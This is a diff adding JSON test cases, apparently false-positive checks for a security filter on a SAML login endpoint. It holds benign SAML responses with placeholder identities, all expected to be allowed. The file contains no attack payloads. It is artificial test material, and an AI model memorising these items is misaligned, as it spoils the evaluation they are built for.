+   "body": "SAMLResponse={{b64,url:<?xml version=\"1.0\" encoding=\"UTF-8\"?><samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"_a41c\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\" Destination=\"https://portal.example.com/saml/acs\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><samlp:Status><samlp:StatusCode Value=\"urn:oasis:names:tc:SAML:2.0:status:Success\"/></samlp:Status><saml:Assertion ID=\"_a41d\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><saml:Subject><saml:NameID Format=\"urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress\">dana.moss@example.com</saml:NameID></saml:Subject><saml:AttributeStatement><saml:Attribute Name=\"mail\" NameFormat=\"urn:oasis:names:tc:SAML:2.0:attrname-format:basic\"><saml:AttributeValue>dana.moss@example.com</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"displayName\"><saml:AttributeValue>Dana Moss</saml:AttributeValue></saml:Attribute></saml:AttributeStatement></saml:Assertion></samlp:Response>}}&RelayState=portal"
+  },
+  {
+   "id": "ben-mail-bare",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/saml/acs",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded",
+    "Origin": "https://login.example.net"
+   },
+   "body": "SAMLResponse={{b64,url:<?xml version=\"1.0\" encoding=\"UTF-8\"?><samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"_a41c\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\" Destination=\"https://portal.example.com/saml/acs\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><samlp:Status><samlp:StatusCode Value=\"urn:oasis:names:tc:SAML:2.0:status:Success\"/></samlp:Status><saml:Assertion ID=\"_a41d\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><saml:Subject><saml:NameID Format=\"urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress\">dana.moss@example.com</saml:NameID></saml:Subject><saml:AttributeStatement><saml:Attribute Name=\"uid\"><saml:AttributeValue>dmoss</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"mail\"><saml:AttributeValue>dana.moss@example.com</saml:AttributeValue></saml:Attribute></saml:AttributeStatement></saml:Assertion></samlp:Response>}}&RelayState=portal"
+  },
+  {
+   "id": "ben-mail-friendly-name",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/saml/acs",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded",
+    "Origin": "https://login.example.net"
+   },
+   "body": "SAMLResponse={{b64,url:<?xml version=\"1.0\" encoding=\"UTF-8\"?><samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"_a41c\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\" Destination=\"https://portal.example.com/saml/acs\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><samlp:Status><samlp:StatusCode Value=\"urn:oasis:names:tc:SAML:2.0:status:Success\"/></samlp:Status><saml:Assertion ID=\"_a41d\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><saml:Subject><saml:NameID Format=\"urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress\">dana.moss@example.com</saml:NameID></saml:Subject><saml:AttributeStatement><saml:Attribute Name=\"urn:oid:0.9.2342.19200300.100.1.3\" NameFormat=\"urn:oasis:names:tc:SAML:2.0:attrname-format:uri\" FriendlyName=\"mail\"><saml:AttributeValue>dana.moss@example.com</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"urn:oid:2.5.4.42\" NameFormat=\"urn:oasis:names:tc:SAML:2.0:attrname-format:uri\" FriendlyName=\"givenName\"><saml:AttributeValue>Dana</saml:AttributeValue></saml:Attribute></saml:AttributeStatement></saml:Assertion></samlp:Response>}}&RelayState=portal"
+  },
+  {
+   "id": "ben-mail-single-quotes",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/saml/acs",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded",
+    "Origin": "https://login.example.net"
+   },
+   "body": "SAMLResponse={{b64,url:<?xml version=\"1.0\" encoding=\"UTF-8\"?><samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"_a41c\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\" Destination=\"https://portal.example.com/saml/acs\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><samlp:Status><samlp:StatusCode Value=\"urn:oasis:names:tc:SAML:2.0:status:Success\"/></samlp:Status><saml:Assertion ID=\"_a41d\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><saml:Subject><saml:NameID Format=\"urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress\">dana.moss@example.com</saml:NameID></saml:Subject><saml:AttributeStatement><saml:Attribute Name='mail'><saml:AttributeValue>dana.moss@example.com</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"displayName\"><saml:AttributeValue>Dana Moss</saml:AttributeValue></saml:Attribute></saml:AttributeStatement></saml:Assertion></samlp:Response>}}&RelayState=portal"
+  },
+  {
+   "id": "ben-mail-indented",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/saml/acs",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded",
+    "Origin": "https://login.example.net"
+   },
+   "body": "SAMLResponse={{b64,url:<?xml version=\"1.0\" encoding=\"UTF-8\"?><samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"_a41c\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\" Destination=\"https://portal.example.com/saml/acs\">\n    <saml:Issuer>https://login.example.net/idp</saml:Issuer>\n    <samlp:Status><samlp:StatusCode Value=\"urn:oasis:names:tc:SAML:2.0:status:Success\"/></samlp:Status>\n    <saml:Assertion ID=\"_a41d\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\"><saml:Issuer>https://login.example.net/idp</saml:Issuer>\n    <saml:Subject><saml:NameID Format=\"urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress\">dana.moss@example.com</saml:NameID></saml:Subject>\n    <saml:AttributeStatement>\n    <saml:Attribute Name=\"mail\" NameFormat=\"urn:oasis:names:tc:SAML:2.0:attrname-format:basic\"><saml:AttributeValue>dana.moss@example.com</saml:AttributeValue></saml:Attribute>\n    <saml:Attribute Name=\"displayName\"><saml:AttributeValue>Dana Moss</saml:AttributeValue></saml:Attribute>\n    </saml:AttributeStatement>\n    </saml:Assertion>\n    </samlp:Response>}}&RelayState=portal"
+  },
+  {
+   "id": "ben-department-ampersand",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/saml/acs",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded",
+    "Origin": "https://login.example.net"
+   },
+   "body": "SAMLResponse={{b64,url:<?xml version=\"1.0\" encoding=\"UTF-8\"?><samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"_a41c\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\" Destination=\"https://portal.example.com/saml/acs\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><samlp:Status><samlp:StatusCode Value=\"urn:oasis:names:tc:SAML:2.0:status:Success\"/></samlp:Status><saml:Assertion ID=\"_a41d\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><saml:Subject><saml:NameID Format=\"urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress\">dana.moss@example.com</saml:NameID></saml:Subject><saml:AttributeStatement><saml:Attribute Name=\"displayName\"><saml:AttributeValue>Dana Moss</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"department\"><saml:AttributeValue>Sales &amp; Service</saml:AttributeValue></saml:Attribute></saml:AttributeStatement></saml:Assertion></samlp:Response>}}&RelayState=portal"
+  },
+  {
+   "id": "ben-company-ampersand",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/saml/acs",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded",
+    "Origin": "https://login.example.net"
+   },
+   "body": "SAMLResponse={{b64,url:<?xml version=\"1.0\" encoding=\"UTF-8\"?><samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"_a41c\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\" Destination=\"https://portal.example.com/saml/acs\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><samlp:Status><samlp:StatusCode Value=\"urn:oasis:names:tc:SAML:2.0:status:Success\"/></samlp:Status><saml:Assertion ID=\"_a41d\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><saml:Subject><saml:NameID Format=\"urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress\">dana.moss@example.com</saml:NameID></saml:Subject><saml:AttributeStatement><saml:Attribute Name=\"displayName\"><saml:AttributeValue>Dana Moss</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"company\"><saml:AttributeValue>Moss &amp; Time Ltd</saml:AttributeValue></saml:Attribute></saml:AttributeStatement></saml:Assertion></samlp:Response>}}&RelayState=portal"
+  },
+  {
+   "id": "ben-groups-ampersand",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/saml/acs",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded",
+    "Origin": "https://login.example.net"
+   },
+   "body": "SAMLResponse={{b64,url:<?xml version=\"1.0\" encoding=\"UTF-8\"?><samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"_a41c\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\" Destination=\"https://portal.example.com/saml/acs\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><samlp:Status><samlp:StatusCode Value=\"urn:oasis:names:tc:SAML:2.0:status:Success\"/></samlp:Status><saml:Assertion ID=\"_a41d\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><saml:Subject><saml:NameID Format=\"urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress\">dana.moss@example.com</saml:NameID></saml:Subject><saml:AttributeStatement><saml:Attribute Name=\"groups\"><saml:AttributeValue>Host &amp; Event Team</saml:AttributeValue><saml:AttributeValue>Research &amp; Development</saml:AttributeValue><saml:AttributeValue>Finance</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"mail\" NameFormat=\"urn:oasis:names:tc:SAML:2.0:attrname-format:basic\"><saml:AttributeValue>dana.moss@example.com</saml:AttributeValue></saml:Attribute></saml:AttributeStatement></saml:Assertion></samlp:Response>}}&RelayState=portal"
+  },
+  {
+   "id": "ben-department-numeric-reference",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/saml/acs",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded",
+    "Origin": "https://login.example.net"
+   },
+   "body": "SAMLResponse={{b64,url:<?xml version=\"1.0\" encoding=\"UTF-8\"?><samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"_a41c\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\" Destination=\"https://portal.example.com/saml/acs\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><samlp:Status><samlp:StatusCode Value=\"urn:oasis:names:tc:SAML:2.0:status:Success\"/></samlp:Status><saml:Assertion ID=\"_a41d\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><saml:Subject><saml:NameID Format=\"urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress\">dana.moss@example.com</saml:NameID></saml:Subject><saml:AttributeStatement><saml:Attribute Name=\"department\"><saml:AttributeValue>Food &#38; Service</saml:AttributeValue></saml:Attribute></saml:AttributeStatement></saml:Assertion></samlp:Response>}}&RelayState=portal"
+  },
+  {
+   "id": "ben-title-lower-case",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/saml/acs",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded",
+    "Origin": "https://login.example.net"
+   },
+   "body": "SAMLResponse={{b64,url:<?xml version=\"1.0\" encoding=\"UTF-8\"?><samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"_a41c\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\" Destination=\"https://portal.example.com/saml/acs\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><samlp:Status><samlp:StatusCode Value=\"urn:oasis:names:tc:SAML:2.0:status:Success\"/></samlp:Status><saml:Assertion ID=\"_a41d\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><saml:Subject><saml:NameID Format=\"urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress\">dana.moss@example.com</saml:NameID></saml:Subject><saml:AttributeStatement><saml:Attribute Name=\"title\"><saml:AttributeValue>Head of parts &amp; service</saml:AttributeValue></saml:Attribute></saml:AttributeStatement></saml:Assertion></samlp:Response>}}&RelayState=portal"
+  },
+  {
+   "id": "ben-destination-query",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/saml/acs",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded",
+    "Origin": "https://login.example.net"
+   },
+   "body": "SAMLResponse={{b64,url:<?xml version=\"1.0\" encoding=\"UTF-8\"?><samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"_a41c\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\" Destination=\"https://portal.example.com/saml/acs?tenant=12&amp;time=morning&amp;host=eu\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><samlp:Status><samlp:StatusCode Value=\"urn:oasis:names:tc:SAML:2.0:status:Success\"/></samlp:Status><saml:Assertion ID=\"_a41d\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><saml:Subject><saml:NameID Format=\"urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress\">dana.moss@example.com</saml:NameID></saml:Subject><saml:AttributeStatement><saml:Attribute Name=\"displayName\"><saml:AttributeValue>Dana Moss</saml:AttributeValue></saml:Attribute></saml:AttributeStatement></saml:Assertion></samlp:Response>}}&RelayState=portal"
+  },
+  {
+   "id": "ben-common-names",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/saml/acs",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded",
+    "Origin": "https://login.example.net"
+   },
+   "body": "SAMLResponse={{b64,url:<?xml version=\"1.0\" encoding=\"UTF-8\"?><samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"_a41c\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\" Destination=\"https://portal.example.com/saml/acs\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><samlp:Status><samlp:StatusCode Value=\"urn:oasis:names:tc:SAML:2.0:status:Success\"/></samlp:Status><saml:Assertion ID=\"_a41d\" Version=\"2.0\" IssueInstant=\"2026-12-14T08:15:00Z\"><saml:Issuer>https://login.example.net/idp</saml:Issuer><saml:Subject><saml:NameID Format=\"urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress\">dana.moss@example.com</saml:NameID></saml:Subject><saml:AttributeStatement><saml:Attribute Name=\"id\"><saml:AttributeValue>example</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"service\"><saml:AttributeValue>example</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"host\"><saml:AttributeValue>example</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"time\"><saml:AttributeValue>example</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"group\"><saml:AttributeValue>example</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"who\"><saml:AttributeValue>example</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"date\"><saml:AttributeValue>example</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"at\"><saml:AttributeValue>example</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"env\"><saml:AttributeValue>example</saml:AttributeValue></saml:Attribute><saml:Attribute Name=\"name\"><saml:AttributeValue>example</saml:AttributeValue></saml:Attribute></saml:AttributeStatement></saml:Assertion></samlp:Response>}}&RelayState=portal"
+  }
+ ]
+}
